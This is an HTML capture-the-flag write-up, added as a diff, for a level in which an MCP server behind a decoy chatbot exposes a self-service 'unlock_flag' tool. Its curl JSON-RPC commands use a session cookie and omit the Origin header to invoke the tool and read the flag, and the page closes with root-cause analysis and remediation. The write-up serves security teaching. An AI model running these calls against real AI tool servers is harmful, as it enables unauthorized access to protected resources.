@@ -1,0 +1,72 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Level 7 — Master of Resources</title>
+<style>
+body{font:15px/1.6 Georgia,'Times New Roman',serif;color:#000;background:#fff;max-width:820px;margin:0 auto;padding:34px 44px 60px}
+h1{font-size:23px;margin:0 0 6px} h2{font-size:17px;border-bottom:1px solid #000;padding-bottom:3px;margin-top:26px}
+code{font-family:Menlo,Consolas,"Courier New",monospace;font-size:12.5px}
+pre{font-family:Menlo,Consolas,"Courier New",monospace;font-size:11.5px;line-height:1.5;border:1px solid #000;
+    background:#fff;padding:9px 11px;white-space:pre-wrap;word-break:break-word;overflow-x:auto;margin:8px 0}
+pre code{font-size:11.5px}
+table{border-collapse:collapse;width:100%;font-size:12.5px;margin:10px 0} th,td{border:1px solid #000;padding:6px 8px;text-align:left}
+img{max-width:100%;border:1px solid #000;display:block;margin:12px 0}
+blockquote{border-left:3px solid #999;margin:10px 0;padding:2px 12px;color:#333}
+ul,ol{padding-left:22px} li{margin:4px 0}
+a{color:#0000ee}
+</style>
+</head>
+<body>
+<h1>Level 7 — Master of Resources</h1>
+<p><strong>Track:</strong> Advanced · <strong>Severity:</strong> High (CVSS 3.1 7.1) · <strong>Flag:</strong> <code>flag-db5f42</code> · <strong>OWASP-LLM 2025:</strong> LLM06 Excessive Agency</p>
+<p>The chat here is a decoy that only points at an MCP server at <code>/level/7/mcp</code>. That server answers any client holding a valid session and exposes a self-service <code>unlock_flag</code> tool, so we bypass the chat and talk JSON-RPC to it directly with <code>curl</code> and no <code>Origin</code> header (the only gate is a browser-only Origin allow-list, which <code>curl</code> sidesteps).</p>
+<h2>Prerequisite — your session cookie</h2>
+<p>Open <strong>DevTools → Network</strong>, click any <code>ctf.arkx.ninja</code> request, and copy the full <code>Cookie:</code> request header. It is a personal, expiring login credential — keep it private.</p>
+<h2>Reproduction (run in a terminal)</h2>
+<pre><code class="language-bash"># 1) Your session cookie
+export MCP_COOKIE='refreshToken=...; idToken=...; accessToken=...; sessionId=...'
+export MCP=https://ctf.arkx.ninja/level/7/mcp
+
+# 2) initialize — capture the mcp-session-id (curl sends no Origin header = the bypass)
+curl -s -D - -o /dev/null -X POST &quot;$MCP&quot; -b &quot;$MCP_COOKIE&quot; \
+  -H 'Content-Type: application/json' -H 'Accept: application/json, text/event-stream' \
+  -d '{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;id&quot;:1,&quot;method&quot;:&quot;initialize&quot;,&quot;params&quot;:{&quot;protocolVersion&quot;:&quot;2024-11-05&quot;,&quot;capabilities&quot;:{},&quot;clientInfo&quot;:{&quot;name&quot;:&quot;poc&quot;,&quot;version&quot;:&quot;1.0&quot;}}}' | grep -i mcp-session-id
+export SID=&lt;value from above&gt;
+
+# 3) helper for every later call
+rpc(){ curl -s -X POST &quot;$MCP&quot; -b &quot;$MCP_COOKIE&quot; -H 'Content-Type: application/json' \
+  -H 'Accept: application/json, text/event-stream' -H &quot;Mcp-Session-Id: $SID&quot; -d &quot;$1&quot;; echo; }
+
+# 4) drive the server
+rpc '{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;method&quot;:&quot;notifications/initialized&quot;}'
+rpc '{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;id&quot;:2,&quot;method&quot;:&quot;resources/list&quot;}'
+#   -&gt; resource://flag (get_flag) and resource://super-secret (decoy)
+rpc '{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;id&quot;:3,&quot;method&quot;:&quot;resources/read&quot;,&quot;params&quot;:{&quot;uri&quot;:&quot;resource://flag&quot;}}'
+#   -&gt; &quot;flag is locked&quot;
+rpc '{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;id&quot;:4,&quot;method&quot;:&quot;tools/call&quot;,&quot;params&quot;:{&quot;name&quot;:&quot;unlock_flag&quot;,&quot;arguments&quot;:{}}}'
+#   -&gt; &quot;Flag has been unlocked! You can now access the flag resource.&quot;
+rpc '{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;id&quot;:5,&quot;method&quot;:&quot;resources/read&quot;,&quot;params&quot;:{&quot;uri&quot;:&quot;resource://flag&quot;}}'
+#   -&gt; &quot;You did it! the flag is: flag-db5f42&quot;
+</code></pre>
+<p>Then submit <code>flag-db5f42</code> in the level UI. See <a href="../repro/L7-mcp.sh"><code>../repro/L7-mcp.sh</code></a> for the complete script. The caller and the "protected" resource are the same principal, so the caller just picks its own lock — the login token only opened the door; the flag was an MCP resource behind that self-service lock.</p>
+<h2>Screenshots</h2>
+<p><img alt="The level — the chat is a decoy pointing at the MCP endpoint" src="../screenshots/L7-master-of-resources/01-intro.png" /></p>
+<p><img alt="Flag accepted in the UI after pulling it from the MCP server" src="../screenshots/L7-master-of-resources/04-solved.png" /></p>
+<blockquote>
+<p>The DevTools request-headers and terminal <code>export</code> screenshots are omitted because they contain live session JWTs; the commands above reproduce every step.</p>
+</blockquote>
+<h2>Analysis</h2>
+<ul>
+<li><strong>Root cause:</strong> no authorization on the MCP layer — <code>resources/read</code> and <code>tools/call</code> aren't checked against the caller. Authorization was delegated to the LLM (a decoy) and to a lock the caller controls.</li>
+<li><strong>Impact:</strong> any logged-in, self-service account can enumerate and read protected resources and invoke privileged tools; the model "safety" is irrelevant because it isn't in the data path.</li>
+<li><strong>Severity:</strong> CVSS 3.1 <strong>7.1 High</strong> — <code>AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:L/A:N</code>.</li>
+<li><strong>OWASP-LLM 2025:</strong> LLM06 Excessive Agency (self-service unlock); LLM02 Sensitive Information Disclosure.</li>
+<li><strong>CWE:</strong> CWE-862 Missing Authorization, CWE-306, CWE-200, CWE-284.</li>
+<li><strong>MITRE ATLAS:</strong> AML.T0012, AML.T0049, AML.T0053, AML.T0057.</li>
+</ul>
+<h2>Remediation</h2>
+<p>Authorize every MCP method server-side against the caller <strong>and</strong> the object. Don't register sensitive data on a shared catalogue. Never expose a privilege-granting tool to the principal it restricts. Don't treat <code>Origin</code> as access control — it only constrains browsers.</p>
+</body>
+</html>
